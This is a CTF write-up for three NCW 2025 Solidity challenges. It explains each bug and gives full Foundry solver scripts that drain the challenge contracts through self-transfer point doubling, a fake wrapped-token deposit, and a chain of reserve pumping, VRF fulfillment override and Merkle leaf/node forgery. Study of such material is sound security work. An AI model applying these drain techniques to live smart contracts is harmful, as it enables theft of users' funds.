@@ -1,0 +1,754 @@
+---
+title: NCW 2025 - Blockchain Writeup (Warmup, Checker ETH, Chess ETH)
+description: Full exploitation notes for all three NCW 2025 blockchain challenges, from warmup logic bugs to Merkle/VRF abuse.
+type: ctf
+tags:
+  - blockchain
+  - ctf
+  - solidity
+  - evm
+publishedAt: '2026-02-23'
+difficulty: hard
+readingTime: '17 min'
+---
+## NCW 2025 - Blockchain Writeup
+
+I played NCW 2025 with team **hengker cupu**, and this year's blockchain track was fun: 2 warm/medium tasks plus 1 hard challenge with multiple moving parts. This page is the full writeup for all three blockchain challenges I solved:
+
+- Kitty's Warmup to Chess and checkers (100 pts)
+- Checker ETH (100 pts)
+- Chess ETH (500 pts)
+
+Challenge dist/code reference used in this writeup:
+(upcoming zip link)
+
+## [100 pts] Kitty's Warmup to Chess and checkers
+
+Description:
+`an easy introductional warm up to chess and checkers`
+
+Target summary (`warmup/Setup.sol`):
+- `setPlayer()` can be called once and seeds us with 100 points.
+- `isSolved()` checks player token balance is at least:
+  `TARGET_POINTS * POINT_TO_TOKEN * 2`
+- `TARGET_POINTS = 10_000`, `POINT_TO_TOKEN = 1e18`
+
+So we need to inflate points to at least `20_000`, claim once, and receive enough ERC20.
+
+### Root cause
+
+Vulnerable snippet (`warmup/KittyWarmup.sol`):
+
+```solidity
+function transferPoints(address from, address to, uint24 points) external {
+    require(msg.sender == from, "only self-managed");
+
+    Allocation memory fromAllocation = allocations[from];
+    Allocation memory toAllocation = allocations[to];
+
+    require(fromAllocation.points >= points, "not enough points");
+
+    allocations[from].points = uint24(fromAllocation.points - points);
+    allocations[to].points = toAllocation.points + uint24(points);
+}
+```
+
+Explanation:
+
+Bug is in `transferPoints` (`warmup/KittyWarmup.sol`).
+
+This is a classic stale-read overwrite when `from == to`:
+- both memory reads capture the same original value
+- first write subtracts
+- second write overwrites using stale `toAllocation` and adds
+
+Net effect when `from == to`: points increase by `+points` (doubling if `points == currentPoints`).
+
+### Exploit strategy
+
+1. Call `setPlayer(player)` (if not yet set).
+2. Loop `transferPoints(player, player, points)`.
+3. Re-read points after each loop until reaching `2 * TARGET_POINTS`.
+4. Call `claim()` once.
+
+### Solver
+
+Full solver used:
+
+```solidity
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.25;
+
+import "forge-std/Script.sol";
+
+interface ISetup {
+    function kitty() external view returns (address);
+    function player() external view returns (address);
+    function setPlayer(address _player) external;
+    function isSolved() external view returns (bool);
+}
+
+interface IKittyWarmup {
+    function TARGET_POINTS() external view returns (uint24);
+    function allocations(address user) external view returns (uint24 points, bool claimed);
+    function transferPoints(address from, address to, uint24 points) external;
+    function claim() external;
+}
+
+contract SolveWarmup is Script {
+    function run() external {
+        string memory rpc = vm.envString("RPC_URL");
+        uint256 pk = vm.envUint("PRIVKEY");
+        address player = vm.envAddress("WALLET_ADDR");
+        address setupAddr = vm.envAddress("SETUP_CONTRACT_ADDR");
+
+        vm.createSelectFork(rpc);
+        vm.startBroadcast(pk);
+
+        ISetup setup = ISetup(setupAddr);
+        IKittyWarmup kitty = IKittyWarmup(setup.kitty());
+
+        address signer = vm.addr(pk);
+
+        address currentPlayer = setup.player();
+        if (currentPlayer == address(0)) {
+            setup.setPlayer(player);
+        } else {
+            require(currentPlayer == player, "player already set to another address");
+        }
+
+        (uint24 points, bool claimed) = kitty.allocations(player);
+        require(!claimed, "already claimed");
+        uint24 goal = kitty.TARGET_POINTS() * 2;
+
+        // transferPoints with from==to doubles the balance because the final write overwrites the subtraction
+        while (points < goal) {
+            kitty.transferPoints(player, player, points);
+            (points,) = kitty.allocations(player);
+        }
+
+        kitty.claim();
+
+        require(setup.isSolved(), "not solved");
+        vm.stopBroadcast();
+    }
+}
+```
+
+Run:
+
+```bash
+forge script warmup/SolveWarmup.s.sol:SolveWarmup \
+  --rpc-url $RPC_URL \
+  --private-key $PRIVKEY \
+  --broadcast -vvvv
+```
+
+FLAG:
+<div style={{ maxWidth: '100%', overflowWrap: 'anywhere', wordBreak: 'break-word' }}>
+  <code>{'NCW{y4k_sud4h_cukup_w4rmup_ny4_lgsng_aja_kerj4in_chall_bwe}'}</code>
+</div>
+
+## [100 pts] Checker ETH
+
+Description:
+`as3ng's favorite sequel to chess eth`
+
+Target summary (`checker-eth/Setup.sol`):
+- setup deposits `100 ether` into `Exchange1` as TETH-backed liquidity.
+- `isSolved()` requires registered `player.balance >= 100 ether`.
+
+### Root cause
+
+Vulnerable snippets (`checker-eth/exchange1/Exchange1.sol`):
+
+Deposit path (`Exchange1._deposit`):
+
+```solidity
+IWrappedTokenTETH(_teth).deposit{value: msg.value}();
+balances[user][_teth] += msg.value;
+```
+
+Withdrawal path (`Exchange1._withdraw`):
+
+```solidity
+uint256 bal = balances[user][_teth];
+require(bal >= amount, "insufficient balance");
+IWrappedTokenTETH(teth).withdraw(user, amount);
+```
+
+Explanation:
+
+In `Exchange1`, deposit and withdraw are inconsistent about token source.
+
+The balance check is against user-supplied `_teth`, but payout always comes from real immutable `teth`.
+
+So we can:
+- deposit using a fake wrapper token that immediately refunds ETH,
+- still get credited in `balances[user][fake]`,
+- then withdraw and force real `teth` payout from setup liquidity.
+
+### Exploit strategy
+
+1. `register()` as player.
+2. Deploy `FakeTETH` with `deposit()` that bounces ETH back.
+3. Repeat `ex1.depositTETH(player, fake)` many times (no real cost).
+4. Call `ex2.withdrawLETH(player, 100 ether)`.
+
+### Solver
+
+Full solver used:
+
+```solidity
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.25;
+
+import "forge-std/Script.sol";
+
+interface ISetup {
+    function exchnge1() external view returns (address);
+    function exchnge2() external view returns (address);
+    function register() external;
+    function isSolved() external view returns (bool);
+}
+
+interface IExchange1 {
+    function depositTETH(address user, address _teth) external payable;
+}
+
+interface IExchange2 {
+    function withdrawLETH(address user, uint256 amount) external;
+}
+
+// Fake wrapped token that simply bounces the sent ETH back to the attacker.
+contract FakeTETH {
+    address payable immutable attacker;
+
+    constructor(address payable _attacker) {
+        attacker = _attacker;
+    }
+
+    function deposit() external payable {
+        (bool ok,) = attacker.call{value: msg.value}("");
+        require(ok, "refund failed");
+    }
+
+    function withdraw(address, uint256) external {}
+}
+
+contract SolveCheckerEth is Script {
+    function run() external {
+        string memory rpc = vm.envString("RPC_URL");
+        uint256 pk = vm.envUint("PRIVKEY");
+        address payable player = payable(vm.envAddress("WALLET_ADDR"));
+        address setupAddr = vm.envAddress("SETUP_CONTRACT_ADDR");
+
+        vm.createSelectFork(rpc);
+        vm.startBroadcast(pk);
+
+        ISetup setup = ISetup(setupAddr);
+        IExchange1 ex1 = IExchange1(setup.exchnge1());
+        IExchange2 ex2 = IExchange2(setup.exchnge2());
+
+        // Become the registered player.
+        setup.register();
+
+        FakeTETH fake = new FakeTETH(player);
+
+        uint256 depositSize = 1 ether;
+        uint256 target = 100 ether;
+        require(player.balance >= depositSize, "need 1 ether seed");
+
+        // Repeatedly "deposit" via the fake wrapper; ETH is refunded but balances grow.
+        uint256 rounds = target / depositSize;
+        for (uint256 i = 0; i < rounds; ++i) {
+            ex1.depositTETH{value: depositSize}(player, address(fake));
+        }
+
+        // Now withdraw the inflated balances, draining the real TETH backing to the player.
+        ex2.withdrawLETH(player, target);
+
+        require(setup.isSolved(), "not solved");
+        vm.stopBroadcast();
+    }
+}
+```
+
+Run:
+
+```bash
+forge script checker-eth/SolveCheckerEth.s.sol:SolveCheckerEth \
+  --rpc-url $RPC_URL \
+  --private-key $PRIVKEY \
+  --broadcast -vvvv
+```
+
+FLAG:
+<div style={{ maxWidth: '100%', overflowWrap: 'anywhere', wordBreak: 'break-word' }}>
+  <code>{'NCW{kepada_dosen_blockchain_tercinta_saya_meminta_maaf_untuk_hasil_uts_saya_yang_mengecewakan_dan_tidak_bisa_ngoding_di_kertas_+_tidak_mengira_untuk_coding_struct_array_untuk_itu_di_chall_yang_saya_buat_saya_membuatnya_tanpa_bergantung_sepenuhnya_dari_ai_(mesikipun_masih_debug_bersama_ai)_dan_untuk_solver_yang_saya_buat_itu_tidak_memakai_bantuan_ai_sama_sekali_sekian_dari_permohonan_maaf_saya_dan_oleh_karena_itu_akan_saya_balas_di_uas}'}</code>
+</div>
+
+## [500 pts] Chess ETH
+
+Description:
+`do you want to play as3ng's favorite game?`
+
+Target summary (`chess-eth/contracts/Setup.sol`):
+- `TARGET` is a `ChessAirdrop` funded with ETH.
+- solved if `address(TARGET).balance == 0`.
+
+This challenge has three gates:
+1. Build reserves `>= 100 ether`
+2. Become VIP via VRF flow
+3. Abuse Merkle-based claim logic to mint profitable tokens and cash out
+
+### Root cause A: reserve pumping for free
+
+Vulnerable source snippet (`chess-eth/contracts/Airdrop.sol`):
+
+```solidity
+function depositChessToken() external payable {
+    chessToken.mint(msg.sender, msg.value);
+    reserves[address(chessToken)][msg.sender] += msg.value;
+}
+
+function sellChessToken(uint256 _amount) external nonReentrant {
+    require(
+        chessToken.balanceOf(msg.sender) >= _amount,
+        "Insufficient balance"
+    );
+    fund(address(chessToken), _amount);
+    payable(msg.sender).transfer(_amount);
+}
+
+function fund(address _token, uint256 _amount) public {
+    (bool ok, ) = _token.call(
+        abi.encodeWithSelector(
+            IERC20.transferFrom.selector,
+            msg.sender,
+            address(this),
+            _amount
+        )
+    );
+    require(ok, "Fund failed");
+    reserves[_token][msg.sender] += _amount;
+}
+```
+
+Explanation:
+
+`depositChessToken()` mints tokens and credits reserves.
+`sellChessToken()` sells tokens back for ETH, but internally `fund()` is called and reserves grow.
+
+By looping:
+- deposit token with ETH
+- immediately sell same amount
+
+we recover ETH while retaining inflated reserve accounting, enough to pass VIP threshold.
+
+### Root cause B: controllable VRF fulfillment
+
+Vulnerable source snippets:
+
+`chess-eth/contracts/Airdrop.sol`
+
+```solidity
+function registerVIP(uint256 _guess) external payable nonReentrant {
+    require(
+        reserves[address(chessToken)][msg.sender] >= 100 ether,
+        "Invalid token reserves"
+    );
+
+    if (msg.value < entryFee) {
+        (bool ok, ) = address(vrfCoord).call(
+            abi.encodeWithSelector(
+                VRFCoordinator.requestRandomWords.selector,
+                keyhash,
+                subscriptionId,
+                REQUEST_CONFIRMATIONS,
+                CALLBACK_GAS_LIMIT,
+                NUM_WORDS
+            )
+        );
+        require(ok, "VRF failed");
+
+        currentUser = msg.sender;
+        currentGuess = _guess;
+    } else {
+        registeredVIP[msg.sender] = true;
+    }
+}
+```
+
+`chess-eth/contracts/oracles/VRFCoordinator.sol`
+
+```solidity
+function fulfillRandomWordsWithOverride(
+    uint256 _requestId,
+    address _consumer,
+    uint256[] memory _words
+) public {
+    // public callable override in challenge coordinator
+    if (_words.length == 0) {
+        _words = new uint256[](req.numWords);
+        for (uint256 i = 0; i < req.numWords; i++) {
+            _words[i] = uint256(keccak256(abi.encode(_requestId, i)));
+        }
+    }
+
+    bytes memory callReq = abi.encodeWithSelector(
+        VRFConsumerBase.rawFulfillRandomWords.selector,
+        _requestId,
+        _words
+    );
+(bool success, ) = _consumer.call{gas: req.callbackGasLimit}(callReq);
+}
+```
+
+Explanation:
+
+`registerVIP` requests randomness via a custom coordinator. The coordinator exposes a callable override path (`fulfillRandomWordsWithOverride` in this challenge environment), so after requesting with chosen `guess`, we force fulfillment with matching random word and become VIP.
+
+### Root cause C: Merkle node/leaf layout confusion
+
+Vulnerable source snippet (`chess-eth/contracts/Airdrop.sol`):
+
+```solidity
+function createAirdrop(
+    bytes[] memory _passwords,
+    uint16[] memory _amounts
+) external payable {
+    for (uint256 i = 0; i < _passwords.length; i++) {
+        bytes memory encoded = abi.encodePacked(
+            uint24(_passwords[i].length),
+            _passwords[i],
+            _amounts[i]
+        );
+        leaves[i] = keccak256(encoded);
+    }
+    bytes32 root = _buildTree(leaves); // internal nodes are keccak(left32 || right32)
+    registeredRoot[root] = true;
+}
+
+function claimAirdrop(
+    bytes32[] memory _proof,
+    bytes32 _root,
+    bytes memory _password,
+    uint16 _amount
+) external {
+    bytes32 leaf = keccak256(
+        abi.encodePacked(uint24(_password.length), _password, _amount)
+    );
+    require(_verify(_proof, _root, leaf), "Invalid proof");
+    chessToken.mint(msg.sender, uint256(_amount));
+}
+```
+
+Explanation:
+
+Leaf format:
+`keccak256(uint24(len) || password || uint16(amount))`
+
+Internal node format:
+`keccak256(left32 || right32)` (64-byte preimage)
+
+If we craft data so leaf preimage is also 64 bytes (`3 + 59 + 2`), an internal node can be reinterpreted as a valid leaf.
+
+The profitable trick used here:
+- mine/choose `h1` with prefix `0x00003b` so it encodes length `59`
+- combine with a controlled `h2`
+- reconstruct fake password from raw bytes of `h1 || h2`
+- submit proof where `node1` is accepted as forged leaf
+- minted amount comes from `uint16(h2)` tail, while create cost stays low
+
+Repeated batch claims mint CHESS cheaply, then `sellChessToken` drains ETH from target.
+
+### Off-chain phase (precompute)
+
+The on-chain exploit is cheap only if we control the leaf shape before sending txs. I used an off-chain mining step to generate collision-friendly inputs.
+
+Off-chain goals:
+1. Find `h1` such that hash prefix is `0x00003b` (so node bytes can be interpreted as leaf `len=59` layout).
+2. Keep `a1 = 0` so create-cost stays minimal.
+3. Find/iterate `h2 > h1` and maximize useful `fakeAmt = uint16(h2)` signal.
+4. Feed mined constants (`pw1`, `a1`) into the on-chain batch exploiter.
+
+I used this script pattern (`chess-eth/offchain/cracker-optimize.js`) to mine cheap `h1`:
+
+```javascript
+const { ethers } = require("ethers");
+
+async function main() {
+  while (true) {
+    const _pw = ethers.randomBytes(4);
+    const packed = ethers.solidityPacked(
+      ["uint24", "bytes", "uint16"],
+      [4, _pw, 0] // force low cost
+    );
+    const hash = ethers.keccak256(packed);
+    if (hash.startsWith("0x00003b")) {
+      console.log(`bytes constant pw1 = hex"${ethers.hexlify(_pw).slice(2)}";`);
+      console.log("uint16 constant a1 = 0;");
+      break;
+    }
+  }
+}
+
+main();
+```
+
+For VRF in your actual solve flow, no separate listener is required:
+1. Call `registerVIP(guess)` from the solver.
+2. Parse `requestId` from emitted logs (`vm.recordLogs()` + `_extractRequestId()`).
+3. Call `fulfillRandomWordsWithOverride(requestId, target, [guess])` directly in the same solver flow.
+
+Minimal run examples:
+
+```bash
+cd /Users/xymbol/Documents/Programmer_College/Code/blockchain_solve/ncw/chess-eth/offchain
+npm i
+node cracker-optimize.js
+```
+
+The attack flow in scripts:
+1. Ensure token is launched (`setup.launch()` if needed)
+2. Pump reserves in loops (`depositChessToken` + `sellChessToken`)
+3. Trigger `registerVIP(guess)` and force VRF callback
+4. Create crafted airdrops + forged leaf claims in batches
+5. Sell minted CHESS into ETH until `TARGET.balance == 0`
+
+Full solver used (`SolveChessEth.s.sol`):
+
+```solidity
+// SPDX-License-Identifier: MIT
+pragma solidity ^0.8.25;
+
+import "forge-std/Script.sol";
+import {Vm} from "forge-std/Vm.sol";
+
+// --- INTERFACES ---
+interface ISetup {
+    function TARGET() external view returns (address);
+    function launch() external payable;
+}
+
+interface IChessToken {
+    function approve(address spender, uint256 amount) external returns (bool);
+    function balanceOf(address owner) external view returns (uint256);
+    function transfer(address to, uint256 amount) external returns (bool);
+}
+
+interface IChessAirdrop {
+    function chessToken() external view returns (address);
+    function depositChessToken() external payable;
+    function registerVIP(uint256 guess) external payable;
+    function createAirdrop(bytes[] calldata passwords, uint16[] calldata amounts) external payable;
+    function claimAirdrop(bytes32[] calldata proof, bytes32 root, bytes calldata password, uint16 amount) external;
+    function sellChessToken(uint256 amount) external;
+    function vrfCoord() external view returns (address);
+}
+
+interface IVRFCoordinator {
+    function fulfillRandomWordsWithOverride(uint256 requestId, address consumer, uint256[] calldata words) external;
+}
+
+// --- EXPLOITER CONTRACT ---
+contract Exploiter {
+    IChessAirdrop target;
+    IChessToken token;
+
+    // --- NEW MINED VALUES (Cost = 0) ---
+    bytes constant pw1 = hex"abab6413";
+    uint16 constant a1 = 0;
+    // -----------------------------------
+
+    constructor(address _target) {
+        target = IChessAirdrop(_target);
+        token = IChessToken(target.chessToken());
+        token.approve(address(target), type(uint256).max);
+    }
+
+    // 1. Pump Reserves
+    function pumpReserves(uint256 loops) external payable {
+        uint256 amt = msg.value;
+        for (uint i = 0; i < loops; i++) {
+            target.depositChessToken{value: amt}();
+            target.sellChessToken(amt);
+        }
+        payable(msg.sender).transfer(address(this).balance);
+    }
+
+    // 2. Register VIP
+    function triggerVIP() external {
+        target.registerVIP{value: 0}(123);
+    }
+
+    // Callback handler (required to prevent revert)
+    function rawFulfillRandomWords(uint256, uint256[] memory) external {}
+
+    // 3. Batch Attack
+    function batchAttack(uint256 salt, uint256 iterations) external payable {
+        bytes[] memory passwords = new bytes[](4);
+        uint16[] memory amounts = new uint16[](4);
+
+        passwords[0] = pw1;
+        amounts[0] = a1;
+        bytes32 h1 = keccak256(
+            abi.encodePacked(bytes3(uint24(pw1.length)), pw1, bytes2(a1))
+        );
+
+        for (uint i = 0; i < iterations; i++) {
+            salt++;
+            bytes memory pw2 = abi.encodePacked(salt, "batch");
+            uint16 a2 = 1;
+            bytes32 h2 = keccak256(
+                abi.encodePacked(bytes3(uint24(pw2.length)), pw2, bytes2(a2))
+            );
+
+            // Skip invalid sort orders
+            if (h2 <= h1) continue;
+
+            passwords[1] = pw2;
+            amounts[1] = a2;
+
+            bytes memory pw3 = abi.encodePacked(salt);
+            bytes memory pw4 = abi.encodePacked(salt, "x");
+            passwords[2] = pw3;
+            amounts[2] = 1;
+            passwords[3] = pw4;
+            amounts[3] = 1;
+
+            bytes32 h3 = keccak256(
+                abi.encodePacked(bytes3(uint24(pw3.length)), pw3, bytes2(uint16(1)))
+            );
+            bytes32 h4 = keccak256(
+                abi.encodePacked(bytes3(uint24(pw4.length)), pw4, bytes2(uint16(1)))
+            );
+
+            bytes32 node1 = keccak256(abi.encodePacked(h1, h2));
+            bytes32 node2 = h3 < h4
+                ? keccak256(abi.encodePacked(h3, h4))
+                : keccak256(abi.encodePacked(h4, h3));
+            bytes32 root = node1 < node2
+                ? keccak256(abi.encodePacked(node1, node2))
+                : keccak256(abi.encodePacked(node2, node1));
+
+            // Create Airdrop (Now costs ~3 wei)
+            target.createAirdrop{value: uint256(a1) + a2 + 2}(passwords, amounts);
+
+            // Reconstruct Fake Password from h1 + h2
+            bytes memory fp = new bytes(59);
+            bytes memory h1b = abi.encodePacked(h1);
+            bytes memory h2b = abi.encodePacked(h2);
+
+            for (uint k = 0; k < 29; ++k) fp[k] = h1b[k + 3];
+            for (uint k = 0; k < 30; ++k) fp[29 + k] = h2b[k];
+
+            // Fake Amt is last 2 bytes of h2 (indices 30, 31 of h2)
+            uint16 fakeAmt = uint16(uint256(h2));
+
+            bytes32[] memory proof = new bytes32[](1);
+            proof[0] = node2;
+
+            try target.claimAirdrop(proof, root, fp, fakeAmt) {} catch {}
+        }
+
+        // Sell tokens for ETH
+        uint256 bal = token.balanceOf(address(this));
+        uint256 targetBal = address(target).balance;
+        if (bal > targetBal) bal = targetBal;
+        if (bal > 0) target.sellChessToken(bal);
+
+        payable(msg.sender).transfer(address(this).balance);
+    }
+
+    receive() external payable {}
+}
+
+contract SolveChessEth is Script {
+    function run() external {
+        uint256 pk = vm.envUint("PRIVKEY");
+        vm.createSelectFork(vm.envString("RPC_URL"));
+        vm.startBroadcast(pk);
+
+        ISetup setup = ISetup(vm.envAddress("SETUP_CONTRACT_ADDR"));
+        IChessAirdrop target = IChessAirdrop(setup.TARGET());
+
+        // 1. Ensure launched
+        if (target.chessToken() == address(0)) setup.launch{value: 0}();
+
+        // 2. Deploy Exploiter
+        Exploiter exploiter = new Exploiter(address(target));
+        console.log("Exploiter deployed:", address(exploiter));
+
+        // 3. Pump Reserves (if needed)
+        // Do it in batches to be safe
+        for (uint i = 0; i < 6; i++) {
+            exploiter.pumpReserves{value: 0.1 ether}(100);
+        }
+
+        // 4. Trigger VIP
+        vm.recordLogs();
+        try exploiter.triggerVIP() {
+            IVRFCoordinator vrf = IVRFCoordinator(target.vrfCoord());
+            uint256 requestId = _extractRequestId();
+            uint256[] memory words = new uint256[](1);
+            words[0] = 123;
+            vrf.fulfillRandomWordsWithOverride(requestId, address(target), words);
+        } catch {
+            console.log("Already VIP or failed trigger");
+        }
+
+        // 5. Drain Loop
+        console.log("Starting drain. Current balance:", address(target).balance);
+        uint256 salt = 100000;
+
+        // Run until drained
+        while (address(target).balance > 0) {
+            // Batch 60 attacks per tx
+            exploiter.batchAttack{value: 0.01 ether}(salt, 60);
+            salt += 60;
+            console.log("Remaining:", address(target).balance);
+        }
+
+        console.log("SOLVED!");
+        vm.stopBroadcast();
+    }
+
+    function _extractRequestId() internal returns (uint256) {
+        Vm.Log[] memory logs = vm.getRecordedLogs();
+        bytes32 topic0 = keccak256(
+            "RandomWordsRequested(bytes32,uint256,uint256,uint64,uint16,uint32,uint32,address)"
+        );
+        for (uint256 i = 0; i < logs.length; ++i) {
+            if (logs[i].topics.length > 0 && logs[i].topics[0] == topic0) {
+                (uint256 requestId, , , , ) = abi.decode(
+                    logs[i].data,
+                    (uint256, uint256, uint16, uint32, uint32)
+                );
+                return requestId;
+            }
+        }
+        revert("requestId not found");
+    }
+}
+```
+
+Run:
+
+```bash
+forge script SolveChessEth.s.sol:SolveChessEth \
+  --rpc-url $RPC_URL \
+  --private-key $PRIVKEY \
+  --broadcast -vvvvv
+```
+
+## Lessons Learned
+
+1. Never mix user-supplied token addresses for accounting with hardcoded token addresses for payout.
+2. If read-modify-write touches two aliases (`from`, `to`), explicitly guard `from != to` or use single storage pointer logic.
+3. Custom VRF/testing coordinators must not expose unrestricted fulfillment helpers in production-like environments.
+4. Merkle leaf encodings with dynamic bytes need strict domain separation from internal node hashing.
+5. CTF exploit scripts should be written as reusable runbooks, not one-shot PoCs.
+
+That's all for NCW blockchain track. Thanks for reading.
